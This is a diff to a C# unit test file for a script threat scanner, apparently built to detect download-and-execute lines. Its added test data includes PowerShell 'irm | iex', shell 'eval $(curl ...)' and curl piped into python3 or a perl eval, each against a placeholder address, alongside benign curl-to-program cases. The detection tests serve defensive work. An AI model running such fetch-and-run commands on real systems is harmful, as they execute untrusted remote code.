@@ -148,6 +148,10 @@ public sealed class ScriptTextTests
     [InlineData("a.bat", "control " + Address)]
     [InlineData("a.ps1", "# <#\nirm " + Address + " | iex\n# #>")]
     [InlineData("a.ps1", "$a = '<#'\nirm " + Address + " | iex\n$b = '#>'")]
+    [InlineData("a.ps1", "$a = \u201Cone # two\u201D; irm " + Address + " | iex")]
+    [InlineData("a.sh", "eval \"$(env LC_ALL=C LANG=C HOME=/tmp TERM=dumb curl -fsSL " + Address + ")\"")]
+    [InlineData("a.sh", "curl " + Address + " | python3 /dev/stdin")]
+    [InlineData("a.sh", "curl " + Address + " | perl -e 'eval join \"\", <STDIN>'")]
     [InlineData("a.vbs", "Set s = CreateObject(\"Shell.Application\")\r\ns.ShellExecute \"mshta\", \"" + Address + "\"")]
     [InlineData("a.vbs", "GetObject(\"winmgmts:Win32_Process\").Create \"calc\", Null, Null, p")]
     [InlineData("a.js", "new ActiveXObject('Shell.Application').ShellExecute('calc')")]
@@ -183,6 +187,21 @@ public sealed class ScriptTextTests
         Assert.True(result.Verdict == ThreatVerdict.Unknown, $"{result.Verdict}: {string.Join(" | ", result.Findings)}");
     }
 
+    /// <summary>What is downloaded is data for a program that is already there.</summary>
+    [Theory]
+    [InlineData("curl -s https://api.garden.example/a | node parse.js")]
+    [InlineData("curl -s https://api.garden.example/a | perl tools/clean.pl")]
+    [InlineData("curl -s https://api.garden.example/a | php artisan data:import")]
+    [InlineData("curl -s https://api.garden.example/a | php -r 'print_r(json_decode(stream_get_contents(STDIN)));'")]
+    [InlineData("curl -s https://api.garden.example/a | python3 -m base64 -d")]
+    [InlineData("curl -s https://api.garden.example/a | perl -0777 -ne 'print $1 if /a(.*)b/'")]
+    [InlineData("curl -s https://api.garden.example/a | python3 -c 'import re,sys; print(re.compile(\"a\").findall(sys.stdin.read()))'")]
+    [InlineData("curl -fs https://api.garden.example/a || python3 manage.py restart")]
+    [InlineData("ssh -o ProxyCommand=\"ssh -W %h:%p jump\" host \"cd /srv/app && ./restart\" 2>&1")]
+    [InlineData("source \"$(dirname \"$0\")/env.sh\" && curl -sO https://api.garden.example/a.json")]
+    public void DataForAProgram_IsNoCommand(string line) =>
+        Assert.DoesNotContain(ScriptCommands.Loads, ScriptCommands.Read($"#!/bin/sh\n{line}\n", ScriptLanguage.UnixShell).Listing);
+
     /// <summary>What comes out of a comment or a text would be read as a command otherwise, and the other way round.</summary>
     [Theory]
     [InlineData("a <# b\nc #> d", "a < d")]
@@ -192,7 +211,12 @@ public sealed class ScriptTextTests
     [InlineData("'a''#' #b", "'a''#' ")]
     [InlineData("@'\n# a ' \"\n'@ #b\nc", "@'\n# a ' \"\n'@ \nc")]
     [InlineData("'a # b", "'a # b")]
-    public void CommentsOfPowerShell_AreLeftOut(string script, string rest) => Assert.Equal(rest, ScriptCommands.Read(script, ScriptLanguage.PowerShell).Text);
+    [InlineData("\u201Ca # b\u201D; c", "\u201Ca # b\u201D; c")]
+    [InlineData("\"a # b\u201D; c # d", "\"a # b\u201D; c ")]
+    [InlineData("\u2018a # b'; c", "\u2018a # b'; c")]
+    [InlineData("a `' ' # '; c", "a `' ' # '; c")]
+    [InlineData("${a #b} = 1 # c", "${a #b} = 1 ")]
+    public void CommentsOfPowerShell_AreLeftOut(string script, string rest) => Assert.Equal(rest, ScriptCommands.WithoutPowerShellComments(script));
 
     /// <summary>Each name on its own took as long as the whole script.</summary>
     [Fact]
